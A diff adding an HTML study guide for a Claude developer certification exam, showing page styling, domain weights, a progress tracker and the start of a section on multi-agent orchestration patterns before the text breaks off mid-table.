@@ -1,0 +1,2263 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="artifact-type" content="narrative">
+  <meta name="design-style" content="briefing">
+  <title>Claude Certified Developer – Professional (CCDV-P) Complete Study Dossier</title>
+  <link href="https://fonts.googleapis.com/css2?family=Source+Serif+4:ital,opsz,wght@0,8..60,400;0,8..60,600;0,8..60,700;1,8..60,400&family=Plus+Jakarta+Sans:wght@400;500;600;700&family=Geist+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      color-scheme: light;
+
+      /* Page and surfaces: warm stone-white paper */
+      --background: #faf9f5;
+      --surface-container-low: #ffffff;
+      --surface-container: #f1efe8;
+      --surface-container-high: #e6e2d6;
+
+      /* Ink */
+      --on-surface: #17181a;
+      --on-surface-variant: #56585c;
+
+      /* Rules */
+      --outline: #17181a;
+      --outline-variant: #dedad0;
+      --button-border-secondary: #c8c4b8;
+
+      /* Accents */
+      --primary: #17181a;
+      --on-primary: #faf9f5;
+      --primary-container: #f2b705;
+      --on-primary-container: #17181a;
+      --secondary: #1f4e5f;
+      --secondary-container: #e3edf0;
+      --tertiary: #785008;
+      --tertiary-container: #f5e6c4;
+      --error: #b42318;
+      --on-error: #ffffff;
+      --error-container: #fceae8;
+
+      /* Data series */
+      --data-1: #1f4e5f;
+      --data-2: #d99000;
+      --data-3: #2b6e52;
+      --data-4: #b84a39;
+      --data-context: #c4bfb2;
+
+      /* Fonts */
+      --font-headline: 'Source Serif 4', serif;
+      --font-body: 'Plus Jakarta Sans', sans-serif;
+      --font-label: 'Geist Mono', monospace;
+
+      /* Shape */
+      --rounded: 0.25rem;
+      --rounded-lg: 0.375rem;
+      --rounded-full: 0.25rem;
+
+      /* Style effects */
+      --section-rule: 1.5px solid var(--outline);
+      --card-border: 1px solid var(--outline-variant);
+      --secondary-border: 1px solid var(--button-border-secondary);
+      --petrol-accent-rule: 3px solid var(--secondary);
+      --gold-accent-rule: 3px solid var(--primary-container);
+      --badge-radius: 2px;
+      --heading-tracking: -0.02em;
+      --label-tracking: 0.08em;
+
+      /* Semantic tokens */
+      --positive: #2b6e52;
+      --positive-container: #e3f0ea;
+      --warning: #d99000;
+      --warning-container: #f5e6c4;
+      --focus: #1f4e5f;
+
+      /* Narrative Type Scale */
+      --display-size: clamp(2.35rem, 1.45rem + 3.4vw, 3.75rem);
+      --headline-size: clamp(1.625rem, 1.2rem + 1.6vw, 2.25rem);
+      --subhead-size: clamp(1.15rem, 1.05rem + 0.45vw, 1.375rem);
+      --body-size: clamp(1rem, 0.96rem + 0.2vw, 1.0625rem);
+      --label-size: clamp(0.72rem, 0.7rem + 0.1vw, 0.78rem);
+
+      /* Spacing scale (4pt base) */
+      --space-xs: 0.25rem;
+      --space-sm: 0.5rem;
+      --space-md: 1rem;
+      --space-lg: 1.5rem;
+      --space-xl: 2.5rem;
+      --space-2xl: 4rem;
+      --space-3xl: 6rem;
+
+      /* Motion */
+      --ease-out: cubic-bezier(0.16, 1, 0.3, 1);
+      --ease-in-out: cubic-bezier(0.65, 0, 0.35, 1);
+      --dur-micro: 120ms;
+      --dur-short: 220ms;
+      --dur-long: 420ms;
+    }
+
+    /* Base reset */
+    *, *::before, *::after { box-sizing: border-box; }
+    html { scroll-behavior: smooth; overflow-x: clip; margin: 0; padding: 0; }
+    body {
+      overflow-x: clip;
+      margin: 0;
+      padding: 0;
+      background: var(--background);
+      color: var(--on-surface);
+      font-family: var(--font-body);
+      font-size: var(--body-size);
+      line-height: 1.62;
+      -webkit-font-smoothing: antialiased;
+    }
+    header { position: static !important; }
+
+    .page-grid {
+      display: grid;
+      grid-template-columns: minmax(0, 1fr);
+      gap: var(--space-xl);
+      padding: var(--space-xl) var(--space-lg) var(--space-3xl);
+      max-width: 1120px;
+      margin: 0 auto;
+      overflow: hidden;
+    }
+    .page-grid * { min-width: 0; }
+
+    /* Focus rings */
+    :focus-visible {
+      outline: 2.5px solid var(--focus);
+      outline-offset: 2px;
+    }
+
+    /* Dossier bar */
+    .dossier-bar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: var(--space-sm);
+      border-bottom: var(--section-rule);
+      padding-bottom: var(--space-sm);
+      margin-bottom: var(--space-md);
+    }
+    .dossier-bar-left {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: var(--space-sm);
+    }
+    .dossier-pill {
+      background: var(--primary-container);
+      color: var(--on-primary-container);
+      font-family: var(--font-body);
+      font-weight: 700;
+      font-size: var(--label-size);
+      letter-spacing: var(--label-tracking);
+      text-transform: uppercase;
+      padding: var(--space-xs) var(--space-sm);
+      border-radius: var(--badge-radius);
+      line-height: 1.2;
+    }
+    .dossier-meta {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 500;
+      color: var(--on-surface-variant);
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+    }
+
+    /* Typography */
+    h1.title {
+      font-family: var(--font-headline);
+      font-weight: 600;
+      font-size: var(--display-size);
+      letter-spacing: var(--heading-tracking);
+      line-height: 1.08;
+      margin: 0;
+      color: var(--on-surface);
+    }
+    h2.section-title {
+      font-family: var(--font-headline);
+      font-weight: 600;
+      font-size: var(--headline-size);
+      letter-spacing: var(--heading-tracking);
+      line-height: 1.15;
+      margin: 0;
+      color: var(--on-surface);
+    }
+    h3.subtopic-title {
+      font-family: var(--font-headline);
+      font-weight: 600;
+      font-size: var(--subhead-size);
+      letter-spacing: -0.01em;
+      line-height: 1.25;
+      margin: 0;
+      color: var(--on-surface);
+    }
+    .standfirst {
+      font-family: var(--font-body);
+      font-weight: 600;
+      font-size: var(--subhead-size);
+      line-height: 1.4;
+      color: var(--secondary);
+      margin: var(--space-sm) 0 0;
+      max-width: 68ch;
+    }
+    p {
+      margin: 0 0 var(--space-md);
+      max-width: 68ch;
+    }
+    p:last-child { margin-bottom: 0; }
+    code {
+      font-family: var(--font-label);
+      font-size: 0.88em;
+      background: var(--surface-container);
+      padding: 0.1em 0.35em;
+      border-radius: var(--badge-radius);
+      color: var(--on-surface);
+    }
+
+    /* Hero overview & figures */
+    .hero-stats {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(min(180px, 100%), 1fr));
+      gap: var(--space-md);
+      margin-top: var(--space-lg);
+    }
+    .figure-card {
+      background: var(--surface-container-low);
+      border: var(--card-border);
+      border-radius: var(--rounded-lg);
+      padding: var(--space-md) var(--space-lg);
+    }
+    .figure-card .label {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 500;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      color: var(--on-surface-variant);
+      margin-bottom: var(--space-xs);
+    }
+    .figure-card .value {
+      font-family: var(--font-headline);
+      font-weight: 600;
+      font-size: clamp(1.5rem, 1.25rem + 0.9vw, 2rem);
+      line-height: 1.1;
+      font-variant-numeric: lining-nums tabular-nums;
+      color: var(--on-surface);
+    }
+    .figure-card .note {
+      font-size: 0.875rem;
+      color: var(--on-surface-variant);
+      margin-top: var(--space-xs);
+    }
+
+    /* Blueprint + Progress split */
+    .overview-grid {
+      display: grid;
+      grid-template-columns: minmax(0, 1.45fr) minmax(0, 1fr);
+      gap: var(--space-lg);
+      align-items: start;
+    }
+
+    .weight-chart-list {
+      display: grid;
+      gap: var(--space-sm);
+      margin-top: var(--space-md);
+    }
+    .weight-row {
+      display: grid;
+      grid-template-columns: 2.2rem minmax(0, 1fr) 3.2rem;
+      align-items: center;
+      gap: var(--space-sm);
+      text-decoration: none;
+      color: inherit;
+      padding: var(--space-xs) var(--space-sm);
+      border-radius: var(--rounded);
+      transition: background-color var(--dur-micro) var(--ease-out);
+      cursor: pointer;
+      border: none;
+      background: transparent;
+      width: 100%;
+      text-align: left;
+      font-family: inherit;
+      min-height: 44px;
+    }
+    .weight-row:hover {
+      background: var(--surface-container);
+    }
+    .index-num {
+      font-family: var(--font-label);
+      font-weight: 600;
+      font-size: var(--label-size);
+      color: var(--secondary);
+      font-variant-numeric: tabular-nums;
+    }
+    .weight-name-wrap {
+      display: flex;
+      flex-direction: column;
+      gap: var(--space-xs);
+    }
+    .weight-name {
+      font-size: 0.9rem;
+      font-weight: 600;
+      color: var(--on-surface);
+      line-height: 1.25;
+    }
+    .weight-track {
+      height: 8px;
+      background: var(--surface-container);
+      border-radius: var(--badge-radius);
+      overflow: hidden;
+    }
+    .weight-fill {
+      height: 100%;
+      background: var(--data-1);
+      border-radius: var(--badge-radius);
+    }
+    .weight-fill--lead {
+      background: var(--data-2);
+    }
+    .weight-pct {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-align: right;
+      font-variant-numeric: tabular-nums;
+      color: var(--on-surface);
+    }
+
+    /* Warm stone aside / Study Cockpit */
+    .aside-box {
+      background: var(--surface-container);
+      border-top: var(--section-rule);
+      padding: var(--space-lg);
+      border-radius: 0 0 var(--rounded-lg) var(--rounded-lg);
+    }
+    .progress-bar-outer {
+      height: 10px;
+      background: var(--surface-container-low);
+      border: var(--card-border);
+      border-radius: var(--badge-radius);
+      overflow: hidden;
+      margin: var(--space-sm) 0 var(--space-md);
+    }
+    .progress-bar-inner {
+      height: 100%;
+      width: 0%;
+      background: var(--positive);
+      transition: width var(--dur-short) var(--ease-out);
+    }
+    .control-group {
+      display: flex;
+      flex-direction: column;
+      gap: var(--space-xs);
+      margin-top: var(--space-md);
+    }
+    .control-label {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      color: var(--on-surface);
+    }
+    .text-input, .select-input {
+      font-family: var(--font-body);
+      font-size: 0.9375rem;
+      color: var(--on-surface);
+      background: var(--surface-container-low);
+      border: var(--secondary-border);
+      border-radius: var(--rounded);
+      padding: 0.55rem var(--space-md);
+      min-height: 44px;
+      width: 100%;
+    }
+    .select-input {
+      padding-right: 2rem;
+    }
+    .btn-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: var(--space-sm);
+      align-items: end;
+      margin-top: var(--space-md);
+    }
+    .btn {
+      font-family: var(--font-body);
+      font-weight: 600;
+      font-size: 0.875rem;
+      border-radius: var(--rounded);
+      padding: 0.55rem var(--space-md);
+      min-height: 44px;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: var(--space-xs);
+      transition: background-color var(--dur-micro) var(--ease-out), color var(--dur-micro) var(--ease-out);
+    }
+    .btn-primary {
+      background: var(--primary);
+      color: var(--on-primary);
+      border: 1px solid var(--primary);
+    }
+    .btn-primary:hover {
+      background: var(--secondary);
+      border-color: var(--secondary);
+    }
+    .btn-secondary {
+      background: var(--surface-container-low);
+      color: var(--on-surface);
+      border: var(--secondary-border);
+    }
+    .btn-secondary:hover {
+      background: var(--surface-container-high);
+    }
+    .btn-danger-armed {
+      background: var(--error);
+      color: var(--on-error);
+      border-color: var(--error);
+    }
+    .status-note {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      color: var(--on-surface-variant);
+      margin-top: var(--space-sm);
+      min-height: 1.2em;
+    }
+
+    /* Quick domain jump strip */
+    .domain-nav-strip {
+      display: flex;
+      flex-wrap: wrap;
+      gap: var(--space-xs);
+      padding: var(--space-md);
+      background: var(--surface-container-low);
+      border: var(--card-border);
+      border-radius: var(--rounded-lg);
+    }
+    .domain-jump-btn {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 500;
+      color: var(--on-surface);
+      background: var(--background);
+      border: var(--card-border);
+      border-radius: var(--rounded);
+      padding: var(--space-xs) var(--space-sm);
+      min-height: 44px;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: var(--space-xs);
+      transition: background-color var(--dur-micro) var(--ease-out);
+    }
+    .domain-jump-btn:hover {
+      background: var(--surface-container);
+    }
+    .domain-jump-btn.is-done {
+      background: var(--positive-container);
+      color: var(--positive);
+      border-color: var(--positive);
+    }
+
+    /* Domain Chapters */
+    .domain-section {
+      padding-top: var(--space-lg);
+      display: grid;
+      gap: var(--space-lg);
+    }
+    .domain-section.is-filtered-out {
+      display: none;
+    }
+    .subtopic-card {
+      background: var(--surface-container-low);
+      border: var(--card-border);
+      border-radius: var(--rounded-lg);
+      padding: var(--space-lg);
+      display: grid;
+      gap: var(--space-md);
+    }
+    .subtopic-card.is-filtered-out {
+      display: none;
+    }
+    .subtopic-card.is-reviewed {
+      border-left: 4px solid var(--positive);
+    }
+    .subtopic-header {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: flex-start;
+      justify-content: space-between;
+      gap: var(--space-md);
+      border-bottom: 1px solid var(--outline-variant);
+      padding-bottom: var(--space-sm);
+    }
+    .subtopic-title-group {
+      display: flex;
+      align-items: baseline;
+      gap: var(--space-sm);
+      flex: 1;
+    }
+    .review-toggle-btn {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      padding: var(--space-xs) var(--space-md);
+      min-height: 44px;
+      border-radius: var(--rounded);
+      border: var(--secondary-border);
+      background: var(--background);
+      color: var(--on-surface);
+      cursor: pointer;
+      white-space: nowrap;
+      transition: background-color var(--dur-micro) var(--ease-out), color var(--dur-micro) var(--ease-out);
+    }
+    .review-toggle-btn:hover {
+      background: var(--surface-container);
+    }
+    .review-toggle-btn[aria-pressed="true"] {
+      background: var(--positive-container);
+      color: var(--positive);
+      border-color: var(--positive);
+    }
+
+    /* Callouts & Grids inside subtopics */
+    .callout-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(min(260px, 100%), 1fr));
+      gap: var(--space-md);
+    }
+    .callout-box {
+      background: var(--background);
+      border-left: var(--petrol-accent-rule);
+      padding: var(--space-md);
+      border-radius: 0 var(--rounded) var(--rounded) 0;
+    }
+    .callout-box--trap {
+      border-left: 3px solid var(--error);
+      background: var(--error-container);
+    }
+    .callout-box--rule {
+      border-left: var(--gold-accent-rule);
+      background: var(--tertiary-container);
+    }
+    .callout-tag {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      margin-bottom: var(--space-xs);
+      color: var(--secondary);
+    }
+    .callout-box--trap .callout-tag {
+      color: var(--error);
+    }
+    .callout-box--rule .callout-tag {
+      color: var(--tertiary);
+    }
+    .clean-list {
+      margin: 0;
+      padding-left: 1.25rem;
+      display: grid;
+      gap: var(--space-xs);
+      max-width: 68ch;
+    }
+    .clean-list li {
+      padding-left: var(--space-xs);
+    }
+
+    /* Tables */
+    .table-wrap {
+      overflow-x: auto;
+      background: var(--surface-container-low);
+      border: var(--card-border);
+      border-radius: var(--rounded-lg);
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.92rem;
+    }
+    th {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      text-align: left;
+      padding: var(--space-sm) var(--space-md);
+      border-bottom: var(--section-rule);
+      background: var(--surface-container);
+      color: var(--on-surface);
+    }
+    td {
+      padding: var(--space-sm) var(--space-md);
+      border-bottom: 1px solid var(--outline-variant);
+      vertical-align: top;
+      font-variant-numeric: tabular-nums;
+    }
+    tr:last-child td {
+      border-bottom: none;
+    }
+
+    /* Collapsible secondary details */
+    details.deep-dive {
+      background: var(--surface-container);
+      border-radius: var(--rounded);
+      padding: var(--space-sm) var(--space-md);
+      border: var(--card-border);
+    }
+    details.deep-dive summary {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      color: var(--secondary);
+      cursor: pointer;
+      min-height: 44px;
+      display: flex;
+      align-items: center;
+    }
+    details.deep-dive[open] summary {
+      margin-bottom: var(--space-sm);
+      border-bottom: 1px solid var(--outline-variant);
+      padding-bottom: var(--space-xs);
+    }
+
+    /* Interactive Scenario Check per domain */
+    .scenario-box {
+      background: var(--surface-container);
+      border-top: var(--section-rule);
+      border-radius: 0 0 var(--rounded-lg) var(--rounded-lg);
+      padding: var(--space-lg);
+      display: grid;
+      gap: var(--space-md);
+    }
+    .scenario-header {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: var(--space-sm);
+    }
+    .tag-amber {
+      background: var(--tertiary-container);
+      color: var(--tertiary);
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: var(--label-tracking);
+      padding: var(--space-xs) var(--space-sm);
+      border-radius: var(--rounded);
+    }
+    .scenario-options {
+      display: grid;
+      gap: var(--space-sm);
+    }
+    .option-btn {
+      text-align: left;
+      font-family: var(--font-body);
+      font-size: 0.95rem;
+      line-height: 1.45;
+      color: var(--on-surface);
+      background: var(--surface-container-low);
+      border: var(--secondary-border);
+      border-radius: var(--rounded);
+      padding: var(--space-sm) var(--space-md);
+      min-height: 44px;
+      cursor: pointer;
+      display: flex;
+      align-items: flex-start;
+      gap: var(--space-sm);
+      transition: background-color var(--dur-micro) var(--ease-out);
+    }
+    .option-btn:hover {
+      background: var(--surface-container-high);
+    }
+    .option-btn.is-correct {
+      background: var(--positive-container);
+      border-color: var(--positive);
+      color: var(--on-surface);
+      font-weight: 600;
+    }
+    .option-btn.is-wrong {
+      background: var(--error-container);
+      border-color: var(--error);
+      color: var(--on-surface);
+    }
+    .option-letter {
+      font-family: var(--font-label);
+      font-weight: 600;
+      color: var(--secondary);
+      flex-shrink: 0;
+    }
+    .scenario-feedback {
+      background: var(--surface-container-low);
+      border-left: 3px solid var(--secondary);
+      padding: var(--space-md);
+      border-radius: 0 var(--rounded) var(--rounded) 0;
+      display: none;
+    }
+    .scenario-feedback.is-visible {
+      display: block;
+    }
+    .scenario-feedback.is-correct-fb {
+      border-left-color: var(--positive);
+    }
+    .scenario-feedback.is-wrong-fb {
+      border-left-color: var(--error);
+    }
+
+    /* Checklist */
+    .checklist-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(min(300px, 100%), 1fr));
+      gap: var(--space-sm);
+    }
+    .check-item {
+      display: flex;
+      align-items: flex-start;
+      gap: var(--space-sm);
+      background: var(--surface-container-low);
+      border: var(--card-border);
+      border-radius: var(--rounded);
+      padding: var(--space-sm) var(--space-md);
+      cursor: pointer;
+      min-height: 44px;
+    }
+    .check-item input[type="checkbox"] {
+      width: 18px;
+      height: 18px;
+      margin-top: 2px;
+      accent-color: var(--secondary);
+      flex-shrink: 0;
+      cursor: pointer;
+    }
+    .check-item.is-checked {
+      background: var(--positive-container);
+      border-color: var(--positive);
+    }
+
+    .empty-filter-msg {
+      display: none;
+      background: var(--surface-container);
+      border-left: var(--gold-accent-rule);
+      padding: var(--space-lg);
+      border-radius: var(--rounded);
+    }
+    .empty-filter-msg.is-visible {
+      display: block;
+    }
+
+    .sources-footer {
+      border-top: var(--section-rule);
+      padding-top: var(--space-lg);
+      margin-top: var(--space-xl);
+      font-size: 0.9rem;
+      color: var(--on-surface-variant);
+    }
+
+    @media (max-width: 780px) {
+      .overview-grid {
+        grid-template-columns: minmax(0, 1fr);
+      }
+    }
+    @media (max-width: 640px) {
+      .page-grid {
+        padding: var(--space-md) var(--space-md) var(--space-2xl);
+        gap: var(--space-lg);
+      }
+      .subtopic-card, .scenario-box, .aside-box, .figure-card {
+        padding: var(--space-md);
+      }
+    }
+    @media (prefers-reduced-motion: reduce) {
+      *, *::before, *::after {
+        animation-duration: 0.01ms !important;
+        transition-duration: 0.01ms !important;
+        scroll-behavior: auto !important;
+      }
+    }
+  </style>
+</head>
+<body>
+  <main class="page-grid">
+
+    <!-- HERO & EXAM BLUEPRINT -->
+    <header>
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">EXAM DOSSIER</span>
+          <span class="dossier-meta">CCDV-P · 8 DOMAINS · 26 SUBTOPICS · CCAR-P CROSSWALK</span>
+        </div>
+        <span class="dossier-meta">NOVEMBER 2026 BLUEPRINT</span>
+      </div>
+      <h1 class="title">Claude Certified Developer – Professional: Complete Study Guide</h1>
+      <p class="standfirst">A structured, readable briefing across every tested domain, subtopic, failure pattern, and exam-day decision rule—built for deep operational recall.</p>
+
+      <div class="hero-stats">
+        <div class="figure-card">
+          <div class="label">Questions</div>
+          <div class="value">70 Items</div>
+          <div class="note">60 scored + 10 unscored trial; no partial credit on multi-select</div>
+        </div>
+        <div class="figure-card">
+          <div class="label">Time &amp; Passing</div>
+          <div class="value">120 min · 720</div>
+          <div class="note">Scaled 100–1,000 (~49/70 correct); $175 USD; valid 12 months</div>
+        </div>
+        <div class="figure-card">
+          <div class="label">Top-2 Domains</div>
+          <div class="value">37% Weight</div>
+          <div class="note">Integration &amp; Grounding (20%) + Agent Architecture (17%)</div>
+        </div>
+        <div class="figure-card">
+          <div class="label">Core Lens</div>
+          <div class="value">Production Ops</div>
+          <div class="note">Evidence-based diagnosis after launch, not basic API syntax</div>
+        </div>
+      </div>
+    </header>
+
+    <!-- WEIGHTS CHART + STUDY COCKPIT -->
+    <section class="overview-grid" aria-label="Blueprint weights and study progress">
+      <div class="figure-card">
+        <div class="dossier-bar">
+          <div class="dossier-bar-left">
+            <span class="dossier-pill">BLUEPRINT</span>
+            <span class="dossier-meta">OFFICIAL DOMAIN WEIGHTS — CLICK ANY ROW TO JUMP</span>
+          </div>
+        </div>
+        <div class="weight-chart-list" id="weight-chart">
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-2')">
+            <span class="index-num">D2</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Production Integration, Reliability &amp; Knowledge Grounding</span>
+              <span class="weight-track"><span class="weight-fill weight-fill--lead" style="width: 100%;"></span></span>
+            </span>
+            <span class="weight-pct">20%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-1')">
+            <span class="index-num">D1</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Advanced Agent Architecture &amp; Orchestration</span>
+              <span class="weight-track"><span class="weight-fill weight-fill--lead" style="width: 85%;"></span></span>
+            </span>
+            <span class="weight-pct">17%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-3')">
+            <span class="index-num">D3</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Observability &amp; Production Monitoring</span>
+              <span class="weight-track"><span class="weight-fill" style="width: 60%;"></span></span>
+            </span>
+            <span class="weight-pct">12%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-5')">
+            <span class="index-num">D5</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Evaluation Engineering &amp; Quality Assurance</span>
+              <span class="weight-track"><span class="weight-fill" style="width: 60%;"></span></span>
+            </span>
+            <span class="weight-pct">12%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-7')">
+            <span class="index-num">D7</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Runtime Guardrails &amp; Production Security</span>
+              <span class="weight-track"><span class="weight-fill" style="width: 55%;"></span></span>
+            </span>
+            <span class="weight-pct">11%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-4')">
+            <span class="index-num">D4</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Advanced Debugging &amp; Incident Response</span>
+              <span class="weight-track"><span class="weight-fill" style="width: 50%;"></span></span>
+            </span>
+            <span class="weight-pct">10%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-8')">
+            <span class="index-num">D8</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Agent Fleet Operations for Software Delivery</span>
+              <span class="weight-track"><span class="weight-fill" style="width: 50%;"></span></span>
+            </span>
+            <span class="weight-pct">10%</span>
+          </button>
+          <button type="button" class="weight-row" onclick="jumpToSection('domain-6')">
+            <span class="index-num">D6</span>
+            <span class="weight-name-wrap">
+              <span class="weight-name">Cost &amp; Latency Optimization at Scale</span>
+              <span class="weight-track"><span class="weight-fill" style="width: 40%;"></span></span>
+            </span>
+            <span class="weight-pct">8%</span>
+          </button>
+        </div>
+      </div>
+
+      <aside class="aside-box" aria-label="Study progress and filter controls">
+        <div class="dossier-bar">
+          <div class="dossier-bar-left">
+            <span class="dossier-pill">STUDY TRACKER</span>
+            <span class="dossier-meta" id="progress-summary-label">0 / 26 SUBTOPICS · 0 / 8 CHECKS</span>
+          </div>
+        </div>
+        <p id="study-status-text">Read each subtopic below at your own pace and mark it reviewed as you build recall. Your progress saves automatically.</p>
+        <div class="progress-bar-outer" role="progressbar" aria-valuemin="0" aria-valuemax="100" aria-valuenow="0" id="overall-progress-bar">
+          <div class="progress-bar-inner" id="overall-progress-fill"></div>
+        </div>
+
+        <div class="control-group">
+          <label class="control-label" for="topic-search">Filter subtopics &amp; decision rules</label>
+          <input type="search" id="topic-search" class="text-input" placeholder="e.g., refusal, compaction, worktree, cache, OIDC…" oninput="applyTopicFilter(this.value)">
+        </div>
+
+        <div class="btn-row">
+          <button type="button" class="btn btn-primary" onclick="exportStudyNotes()">Export Progress Summary</button>
+          <button type="button" class="btn btn-secondary" id="reset-progress-btn" onclick="resetStudyProgress(this)">Reset Progress</button>
+        </div>
+        <div class="status-note" id="cockpit-message" aria-live="polite"></div>
+      </aside>
+    </section>
+
+    <!-- QUICK JUMP STRIP -->
+    <nav class="domain-nav-strip" aria-label="Quick domain jump links">
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-1')" id="nav-d1">01 Architecture (17%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-2')" id="nav-d2">02 Integration &amp; RAG (20%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-3')" id="nav-d3">03 Observability (12%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-4')" id="nav-d4">04 Debugging (10%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-5')" id="nav-d5">05 Evaluation (12%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-6')" id="nav-d6">06 Cost &amp; Latency (8%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-7')" id="nav-d7">07 Security (11%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('domain-8')" id="nav-d8">08 Fleet Ops (10%)</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('cheat-sheet')">Decision Rules &amp; Traps</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('ccarp-bridge')">CCAR-P Crosswalk</button>
+      <button type="button" class="domain-jump-btn" onclick="jumpToSection('pre-exam-checklist')">Final Checklist</button>
+    </nav>
+
+    <div class="empty-filter-msg" id="empty-filter-msg">
+      <strong>No matching subtopics found.</strong> Clear the search box to restore all 8 domains and 26 subtopics.
+    </div>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 1 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-1" data-domain="1">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 01</span>
+          <span class="dossier-meta">17% OF EXAM · ~10 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d1-counter">0 / 4 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Advanced Agent Architecture and Orchestration</h2>
+      <p class="standfirst">Design multi-agent systems that isolate context cleanly, survive crashes without repeating side effects, pick workflows over agents when trace data proves it, and manage memory at the context limit.</p>
+
+      <!-- 1.1 -->
+      <article class="subtopic-card" id="sub-1-1" data-keywords="multi-agent supervisor worker parallel dispatch handoff approval fatigue subagent team workflow">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">1.1</span>
+            <h3 class="subtopic-title">Multi-Agent Orchestration, Handoff Contracts &amp; Approval Flows</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="1-1" aria-pressed="false" onclick="toggleSubtopicReview('1-1')">Mark reviewed</button>
+        </div>
+        <p>Production multi-agent architectures fail most often at the seams between agents—when raw payloads overflow the supervisor, parallel branches collide on shared assumptions, or humans rubber-stamp endless approval prompts.</p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>Pattern</th>
+                <th>How It Works</th>
+                <th>Primary Failure Mode &amp; Fix</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><strong>Supervisor / Worker</strong></td>
+                <td>An orchestrator plans, dispatches subtasks, and synthesizes results.</td>
+                <td>Workers return multi-page raw excerpts that push the supervisor past compaction. Fix: return <strong>compact summaries plus exact passage IDs/citations</strong> so audits stay traceable without bloating context.</td>
+              </tr>
+              <tr>
+                <td><strong>Parallel Dispatch</strong></td>
+                <td>Independent subtasks run concurrently in isolated contexts.</td>
+                <td>Hidden dependencies or conflicting answers arrive without a merge rule. Fix: attach <strong>dependency-version checks</strong> (reject stale results and selectively recompute affected slices) and <strong>case/task idempotency keys</strong> so disagreements escalate to review.</td>
+              </tr>
+              <tr>
+                <td><strong>Delegation with Context Isolation</strong></td>
+                <td>Each subagent receives only the context required for its task.</td>
+                <td>Over-sharing leaks data and spikes cost; under-sharing forces the subagent to guess. Fix: define explicit handoff contracts.</td>
+              </tr>
+              <tr>
+                <td><strong>Approval Flow (HITL)</strong></td>
+                <td>Execution pauses for a human before consequential actions.</td>
+                <td>Approving every item causes reviewer fatigue (4-second rubber-stamping during mass disruptions). Fix: gate only <strong>irreversible or high-stakes exceptions</strong>, or approve policy-bounded batches.</td>
